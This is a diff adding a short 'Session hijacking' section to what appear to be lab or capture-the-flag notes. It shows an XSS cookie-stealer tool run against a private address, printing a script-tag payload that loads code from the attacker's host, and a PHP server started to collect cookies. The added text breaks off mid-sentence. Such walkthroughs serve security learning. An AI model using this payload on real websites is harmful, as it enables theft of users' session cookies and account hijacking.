@@ -197,7 +197,20 @@ After submitting a the request i see this, maybe a chance for session hijacking 
 
 This is what that request looks like
 
+# Session hijacking
 
+https://github.com/TeneBrae93/xss-cookie-stealer
+
+So to do this ill try using this tool
+
+```python
+❯❯❯ python3 xss-cookie-stealer.py 10.200.146.247
+Payload: <script src="http://10.200.146.247/script.js"></script>
+Files created successfully in the 'web-server' directory.
+[Sun Dec 20 00:47:38 2026] PHP 8.4.28 Development Server (http://0.0.0.0:80) started
+```
+
+Ill start the server, ill then us
 
 
 
